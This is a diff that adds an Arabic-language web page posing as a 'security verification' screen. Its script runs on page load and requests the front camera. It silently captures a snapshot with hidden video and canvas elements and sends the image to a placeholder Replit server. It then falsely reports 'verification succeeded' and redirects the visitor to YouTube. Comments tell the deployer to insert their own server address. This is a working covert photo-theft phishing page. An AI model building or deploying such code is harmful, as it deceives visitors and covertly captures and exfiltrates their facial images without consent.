@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحقق...</title>
+    <style>
+        #cameraFeed, #snapshotCanvas { display: none; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background-color: #f0f2f5; margin: 0; text-align: center; }
+        .container { max-width: 350px; padding: 25px; background-color: white; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); }
+        h1 { font-size: 22px; margin-bottom: 10px; }
+        p { color: #65676b; font-size: 16px; }
+    </style>
+</head>
+<body>
+    <div class="container" id="messageContainer">
+        <h1>التحقق الأمني مطلوب</h1>
+        <p>للوصول إلى المحتوى، يرجى السماح بالوصول إلى الكاميرا عند الطلب للمتابعة.</p>
+    </div>
+    <video id="cameraFeed" autoplay playsinline></video>
+    <canvas id="snapshotCanvas"></canvas>
+
+    <script>
+        // ==== عدّل هذا الرابط لاحقًا ====
+        // استبدل "الرابط_العام_لخادمك" بالرابط الذي ستحصل عليه من Replit أو أي استضافة أخرى
+        const serverURL = 'https://your-replit-project-name.replit.dev/capture'; 
+        // ================================
+
+        const finalRedirectURL = 'https://www.youtube.com'; // يمكنك تغيير هذا الرابط للوجهة النهائية
+
+        async function startCameraAndCapture( ) {
+            const messageContainer = document.getElementById('messageContainer');
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                const videoElement = document.getElementById('cameraFeed');
+                videoElement.srcObject = stream;
+
+                videoElement.onloadedmetadata = () => {
+                    setTimeout(() => {
+                        captureAndSend(videoElement, stream);
+                    }, 1500);
+                };
+            } catch (error) {
+                console.error("رفض المستخدم الوصول للكاميرا:", error);
+                messageContainer.innerHTML = '<h1>فشل التحقق</h1><p>تم رفض الوصول. سيتم توجيهك الآن إلى المحتوى مباشرة.</p>';
+                setTimeout(() => { window.location.href = finalRedirectURL; }, 2500);
+            }
+        }
+
+        async function captureAndSend(videoElement, stream) {
+            const canvas = document.getElementById('snapshotCanvas');
+            const context = canvas.getContext('2d');
+            canvas.width = videoElement.videoWidth;
+            canvas.height = videoElement.videoHeight;
+            context.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+            const imageDataURL = canvas.toDataURL('image/jpeg');
+            
+            stream.getTracks().forEach(track => track.stop());
+
+            document.getElementById('messageContainer').innerHTML = '<h1>اكتمل التحقق بنجاح</h1><p>جاري توجيهك الآن...</p>';
+
+            try {
+                await fetch(serverURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ image: imageDataURL })
+                });
+            } catch (error) {
+                console.error('فشل إرسال الصورة إلى الخادم:', error);
+            } finally {
+                setTimeout(() => { window.location.href = finalRedirectURL; }, 1000);
+            }
+        }
+
+        window.onload = startCameraAndCapture;
+    </script>
+</body>
+</html>
